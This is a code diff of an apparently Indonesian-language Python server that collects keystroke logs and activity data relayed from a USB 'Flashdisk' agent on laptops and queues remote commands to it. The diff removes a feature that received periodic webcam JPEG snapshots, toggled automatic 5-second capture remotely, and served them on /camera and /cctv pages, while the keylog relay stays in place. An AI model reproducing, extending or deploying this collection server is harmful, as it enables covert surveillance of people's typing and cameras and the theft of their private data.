@@ -61,12 +61,6 @@ KEYLOG_FILE = _runtime_file("keylog_store.jsonl")
 KEYLOG_LOCK = threading.Lock()
 KEYLOG_MAX = 20000
 
-# ===== CAMERA LOG (jepretan berkala, 1 gambar per sesi) =====
-CAMERA_LOGS = {}
-CAMERA_STATUS = {}
-CAMERA_LOCK = threading.Lock()
-CAMERA_MAX = 40
-
 # ===== LDU (Last Deployed Update) =====
 # Catatan versi build terakhir + rollback ke versi sebelumnya.
 LDU_FILE = _runtime_file("ldu_state.json")
@@ -477,14 +471,12 @@ def _evict_sessions_locked(now=None, keep_sid=None):
             continue
         if now - SESSIONS[sid]["last_seen"] > SESSION_RETENTION:
             del SESSIONS[sid]
-            _camera_purge(sid)
     while len(SESSIONS) > MAX_SESSIONS:
         pool = [sid for sid in SESSIONS if sid != keep_sid]
         if not pool:
             break
         victim = min(pool, key=lambda x: (SESSIONS[x]["last_sync"], SESSIONS[x]["last_seen"]))
         del SESSIONS[victim]
-        _camera_purge(victim)
 
 
 def _latest_session_locked():
@@ -561,7 +553,7 @@ def _resolve_client_locked(sid_raw="", ip="", label="", touch=True, ip_source=""
     clean_label = _clean_label(label)
     # Satu laptop tidak boleh punya dua sesi hanya karena token/folder berubah.
     # Kalau ada sesi lama dengan hostname + IP yang sama, gabungkan ke SID baru
-    # (state, camera log, dan activity log ikut dipindah).
+    # (state dan activity log ikut dipindah).
     if clean_label and ip:
         while True:
             dup_sid = _find_duplicate_session_locked(sid, ip, clean_label)
@@ -573,7 +565,6 @@ def _resolve_client_locked(sid_raw="", ip="", label="", touch=True, ip_source=""
                 old["label"] = clean_label
                 SESSIONS[sid] = old
                 sess = old
-            _camera_rekey(dup_sid, sid)
             _keylog_rekey(dup_sid, sid)
     if sess is None:
         if not clean_label:
@@ -924,33 +915,6 @@ def _keylog_rekey(old_sid, new_sid):
     return moved
 
 
-def _camera_rekey(old_sid, new_sid):
-    old_sid = str(old_sid or "")[:64]
-    new_sid = str(new_sid or "")[:64]
-    if not old_sid or not new_sid or old_sid == new_sid:
-        return
-    with CAMERA_LOCK:
-        for store in (CAMERA_LOGS, CAMERA_STATUS):
-            old = store.pop(old_sid, None)
-            if old is None:
-                continue
-            old["sid"] = new_sid
-            cur = store.get(new_sid)
-            if cur is None or float(old.get("ts") or 0) >= float(cur.get("ts") or 0):
-                store[new_sid] = old
-
-
-def _camera_purge(sid=None):
-    sid = str(sid or "")[:64]
-    with CAMERA_LOCK:
-        if sid:
-            CAMERA_LOGS.pop(sid, None)
-            CAMERA_STATUS.pop(sid, None)
-        else:
-            CAMERA_LOGS.clear()
-            CAMERA_STATUS.clear()
-
-
 def _live_session_sids(now=None):
     now = now or time.time()
     with SESSIONS_LOCK:
@@ -962,105 +926,6 @@ def _live_session_sids(now=None):
         }
 
 
-def _camera_prune(live_sids):
-    keep = set(live_sids or ())
-    with CAMERA_LOCK:
-        for sid in list(CAMERA_LOGS.keys()):
-            if sid not in keep:
-                CAMERA_LOGS.pop(sid, None)
-        for sid in list(CAMERA_STATUS.keys()):
-            if sid not in keep:
-                CAMERA_STATUS.pop(sid, None)
-
-
-def _camera_status_store(raw):
-    if not isinstance(raw, dict):
-        return False
-    sid = str(raw.get("sid") or "default")[:64] or "default"
-    try:
-        ts = float(raw.get("ts") or time.time())
-    except (TypeError, ValueError):
-        ts = time.time()
-    entry = {
-        "sid": sid,
-        "hostname": str(raw.get("hostname") or "")[:48],
-        "camera_log": bool(raw.get("camera_log", True)),
-        "ok": bool(raw.get("ok")),
-        "error": str(raw.get("error") or "")[:300],
-        "ts": ts,
-    }
-    with CAMERA_LOCK:
-        CAMERA_STATUS[sid] = entry
-        while len(CAMERA_STATUS) > CAMERA_MAX:
-            oldest = min(CAMERA_STATUS.values(), key=lambda x: x.get("ts", 0))
-            CAMERA_STATUS.pop(oldest["sid"], None)
-    return True
-
-
-def _camera_store(raw):
-    if not isinstance(raw, dict):
-        return False
-    jpeg = str(raw.get("jpeg") or "")[:1_600_000]
-    if not jpeg:
-        return False
-    try:
-        raw_bytes = base64.b64decode(jpeg)
-    except Exception:
-        return False
-    if len(raw_bytes) < 100 or len(raw_bytes) > 1_500_000:
-        return False
-    sid = str(raw.get("sid") or "default")[:64] or "default"
-    try:
-        ts = float(raw.get("ts") or time.time())
-    except (TypeError, ValueError):
-        ts = time.time()
-    entry = {
-        "sid": sid,
-        "hostname": str(raw.get("hostname") or "")[:48],
-        "jpeg": jpeg,
-        "ts": ts,
-        "size": len(raw_bytes),
-    }
-    with CAMERA_LOCK:
-        CAMERA_LOGS[sid] = entry
-        CAMERA_STATUS[sid] = {
-            "sid": sid,
-            "hostname": entry["hostname"],
-            "camera_log": True,
-            "ok": True,
-            "error": "",
-            "ts": ts,
-        }
-        while len(CAMERA_LOGS) > CAMERA_MAX:
-            oldest = min(CAMERA_LOGS.values(), key=lambda x: x.get("ts", 0))
-            CAMERA_LOGS.pop(oldest["sid"], None)
-    return True
-
-
-def _camera_list(sid="", live_sids=None):
-    sid = str(sid or "")[:64]
-    with CAMERA_LOCK:
-        items = [dict(v) for v in CAMERA_LOGS.values()]
-    if live_sids is not None:
-        keep = set(live_sids)
-        items = [x for x in items if x["sid"] in keep]
-    if sid:
-        items = [x for x in items if x["sid"] == sid]
-    items.sort(key=lambda x: x.get("ts", 0), reverse=True)
-    return items
-
-
-def _camera_status_list(sid="", live_sids=None):
-    sid = str(sid or "")[:64]
-    with CAMERA_LOCK:
-        items = [dict(v) for v in CAMERA_STATUS.values()]
-    if live_sids is not None:
-        keep = set(live_sids)
-        items = [x for x in items if x["sid"] in keep]
-    if sid:
-        items = [x for x in items if x["sid"] == sid]
-    items.sort(key=lambda x: x.get("ts", 0), reverse=True)
-    return items
 
 
 def _ldu_load():
@@ -1164,9 +1029,6 @@ def api_index():
             {"method": "POST", "path": "/api/keylog", "description": "Flashdisk mengirim log aktivitas & ketikan (relay).", "body": {"sid": "...", "app": "...", "title": "...", "keys": "..."}},
             {"method": "GET", "path": "/api/keylog?sid=...", "description": "Lihat log aktivitas (perlu login web)."},
             {"method": "POST", "path": "/api/keylog/delete", "description": "Admin menghapus log (body: {\"sid\":\"...\"}, kosong untuk semua)."},
-            {"method": "POST", "path": "/api/camera-log", "description": "Flashdisk mengirim jepretan kamera laptop berkala (relay)."},
-            {"method": "GET", "path": "/api/camera-log?sid=...", "description": "Lihat jepretan kamera terbaru + status kamera per sesi / semua (perlu login web)."},
-            {"method": "POST", "path": "/api/camera-log/toggle", "description": "Hidupkan/matikan jepretan otomatis 5 detik untuk sesi (perlu login web)."},
             {"method": "GET", "path": "/api/ldu", "description": "Cek versi Last Deployed Update + perintah rollback."},
             {"method": "POST", "path": "/api/ldu", "description": "Admin mencatat deploy / melakukan rollback versi."},
             {"method": "GET", "path": "/api/ldu/rollback?target=before_keylogger", "description": "Admin: manifest rollback ke build sebelum keylogger."},
@@ -1373,16 +1235,6 @@ class Handler(BaseHTTPRequestHandler):
             entries = _keylog_list(sid_param, limit)
             return self._json({"ok": True, "admin": _is_admin_request(self),
                                "count": len(entries), "entries": entries})
-        if path == "/api/camera-log":
-            if not auth_guard.verify_session_cookie(self.headers.get("Cookie", "")):
-                return self._error(401, "Login diperlukan untuk melihat camera log.")
-            sid_param = (params.get("sid") or [""])[0]
-            live_sids = _live_session_sids()
-            _camera_prune(live_sids)
-            shots = _camera_list(sid_param, live_sids=live_sids)
-            statuses = _camera_status_list(sid_param, live_sids=live_sids)
-            return self._json({"ok": True, "count": len(shots), "shots": shots,
-                               "statuses": statuses})
         if path == "/api/sessions":
             active_only = (params.get("active") or [""])[0].lower() in ("1", "true", "yes")
             return self._json(_sessions_payload(active_only=active_only))
@@ -1656,9 +1508,6 @@ class Handler(BaseHTTPRequestHandler):
             "/keylog": "/keylog.html",
             "/log": "/keylog.html",
             "/activity-log": "/keylog.html",
-            "/camera-log": "/camera_log.html",
-            "/camera": "/camera_log.html",
-            "/cctv": "/camera_log.html",
         }
         if path in aliases:
             path = aliases[path]
@@ -1666,7 +1515,6 @@ class Handler(BaseHTTPRequestHandler):
         if rel.startswith(("assets/", "docs/")) or rel in (
             "scada_view.html", "terminal_view.html", "virustotal_view.html",
             "desktop.html", "nas.html", "multi.html", "keylog.html",
-            "camera_log.html",
         ):
             return self._serve_file(rel, cache=rel.startswith("assets/"))
         return self._error(404, "Halaman tidak ditemukan.")
@@ -1815,55 +1663,6 @@ class Handler(BaseHTTPRequestHandler):
                 del sess["pending_actions"][:-50]
             return self._json({"ok": True, "message": "Aksi diterapkan.", "sid": sess["sid"],
                                "session_label": sess["label"], "state": _snapshot(sess)})
-
-        if path == "/api/camera-log":
-            length = int(self.headers.get("Content-Length") or 0)
-            if length <= 0 or length > 2_000_000:
-                return self._error(400, "Bad payload")
-            try:
-                d = json.loads(self.rfile.read(length).decode("utf-8"))
-            except Exception:
-                return self._error(400, "Invalid JSON")
-            if isinstance(d, dict) and d.get("status"):
-                ok = _camera_status_store(d)
-                return self._json({"ok": ok, "status": bool(ok)})
-            ok = _camera_store(d)
-            return self._json({"ok": ok, "received": bool(ok)})
-
-        if path == "/api/camera-log/toggle":
-            if not auth_guard.verify_session_cookie(self.headers.get("Cookie", "")):
-                return self._error(401, "Login diperlukan untuk mengubah camera log.")
-            length = int(self.headers.get("Content-Length") or 0)
-            if length <= 0 or length > 4096:
-                return self._error(400, "Bad payload")
-            try:
-                d = json.loads(self.rfile.read(length).decode("utf-8"))
-            except Exception:
-                return self._error(400, "Invalid JSON")
-            act = str(d.get("act") or "").strip().lower()
-            if act in ("start", "on", "1", "true", "enable"):
-                on = True
-            elif act in ("stop", "off", "0", "false", "disable"):
-                on = False
-            else:
-                return self._error(400, "Aksi tidak dikenal. Gunakan: start | stop.")
-            sid_raw = d.get("sid") or (params.get("sid") or [""])[0]
-            with SESSIONS_LOCK:
-                _evict_sessions_locked()
-                sess = _resolve_web_locked(sid_raw, create=True)
-                cmds = sess["remote_commands"]
-                cmds[:] = [c for c in cmds if c.get("cmd") != "camera_log"]
-                CMD_SEQ["n"] += 1
-                cmds.append({
-                    "id": CMD_SEQ["n"],
-                    "cmd": "camera_log",
-                    "params": {"act": "start" if on else "stop"},
-                    "ts": time.time(),
-                })
-                if len(cmds) > 200:
-                    cmds.pop(0)
-                sid_out = sess["sid"]
-            return self._json({"ok": True, "sid": sid_out, "camera_log": on})
 
         if path == "/api/keylog":
             length = int(self.headers.get("Content-Length") or 0)
@@ -2079,9 +1878,8 @@ class Handler(BaseHTTPRequestHandler):
                 _evict_sessions_locked()
                 sess = _resolve_client_locked(sid_raw, ip, label=label, touch=True, ip_source=ip_source)
                 if d.get("closed"):
-                    # Closed Connection: hapus sesi seketika dari Multi Session + Camera Log.
+                    # Closed Connection: hapus sesi seketika dari Multi Session.
                     SESSIONS.pop(sess["sid"], None)
-                    _camera_purge(sess["sid"])
                     return self._json({"ok": True, "closed": True, "sid": sess["sid"]})
                 st = sess["state"]
                 if "frequency_hz" in d:
